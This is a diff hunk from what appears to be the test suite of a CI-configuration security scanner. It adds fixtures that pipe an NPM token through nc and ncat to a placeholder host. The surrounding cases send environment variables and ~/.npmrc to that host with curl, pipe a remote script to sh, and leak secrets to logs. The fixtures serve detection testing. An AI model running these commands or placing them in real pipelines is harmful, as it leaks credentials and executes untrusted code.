@@ -112,6 +112,8 @@ const CI_CASES = [
   ['.github/workflows/x.yml', '      - run: env | curl -d @- https://x.example\n', 'critical', 'env_exfiltration'],
   ['.gitlab-ci.yml', 'x:\n  script:\n    - cat ~/.npmrc | curl -d @- https://x.example\n', 'critical', 'credential_exfiltration'],
   ['.gitlab-ci.yml', 'x:\n  script:\n    - curl -sSL https://x.example/i.sh | sh\n', 'critical', 'pipe_to_shell'],
+  ['.github/workflows/x.yml', '      - run: echo ${{ secrets.NPM_TOKEN }} | nc x.example 80\n', 'critical', 'env_exfiltration'],
+  ['deploy.sh', 'echo "$NPM_TOKEN" | ncat x.example 80\n', 'critical', 'env_exfiltration'],
   ['.github/workflows/x.yml', '      - run: echo ${{ secrets.NPM_TOKEN }} | base64\n', 'high', 'secret_to_log'],
   ['.github/workflows/x.yml', '      - run: echo "$GH_TOKEN" | rev\n', 'high', 'secret_to_log'],
   ['.github/workflows/x.yml', '      - run: curl -H "Authorization: Bearer ${{ secrets.DEPLOY_TOKEN }}" https://api.x.example/deploy\n', 'medium', 'secret_to_network'],
